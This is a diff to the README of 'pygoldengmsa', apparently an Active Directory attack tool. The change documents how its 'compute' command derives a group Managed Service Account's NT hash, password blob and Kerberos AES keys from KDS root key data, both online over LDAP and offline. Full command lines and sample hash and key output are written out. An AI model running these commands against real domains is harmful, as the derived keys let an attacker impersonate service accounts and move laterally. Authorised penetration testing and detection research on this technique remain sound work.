@@ -109,6 +109,7 @@ pygoldengmsa compute S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domai
 ```
 NT Hash:                 1c368c74ef1bcbd4892c95a8d6de0f30
 NT Hash (LM:NT):         aad3b435b51404eeaad3b435b51404ee:1c368c74ef1bcbd4892c95a8d6de0f30
+Password Blob (Base64):  DNcfjC58...
 ```
 
 ![Compute gMSA Password (Online)](docs/onlineCompute.png)
@@ -124,6 +125,35 @@ pygoldengmsa compute S-1-5-21-...-1104 \
 ```
 
 ![Compute gMSA Password (Offline)](docs/offlineCompute.png)
+
+### Compute gMSA Password with AES Keys (Online or Offline)
+
+When the gMSA account name is known, `compute` also outputs Kerberos AES-256 and AES-128 keys in the same run — no separate `convert` step needed.
+
+**Online mode** — the account name is resolved automatically from LDAP:
+
+```bash
+pygoldengmsa compute S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
+```
+
+**Offline mode** — pass the gMSA account name via `-u` (no LDAP auth happens in offline mode, so `-u` is used for the salt):
+
+```bash
+pygoldengmsa compute S-1-5-21-...-1104 \
+    --kdskey 'AQAAAOlMCM5U37Qv...<base64>...' \
+    --pwdid 'AQAAAEtEU0sC...<base64>...' \
+    -u svc_sql$ -d domain.local
+```
+
+```
+NT Hash:                 1c368c74ef1bcbd4892c95a8d6de0f30
+NT Hash (LM:NT):         aad3b435b51404eeaad3b435b51404ee:1c368c74ef1bcbd4892c95a8d6de0f30
+Password Blob (Base64):  DNcfjC58...
+AES-256 Key:             8de3f9a1c07b42d6e5a8903f15c2b7d4...
+AES-128 Key:             92b1f5c04e77a3d1...
+```
+
+The AES keys use the Kerberos string-to-key function (RFC 3961/3962) with the machine-account salt `UPPERDOMAINhost<name>.<domain>`.
 
 ### Generate msds-ManagedPasswordID Wordlist
 
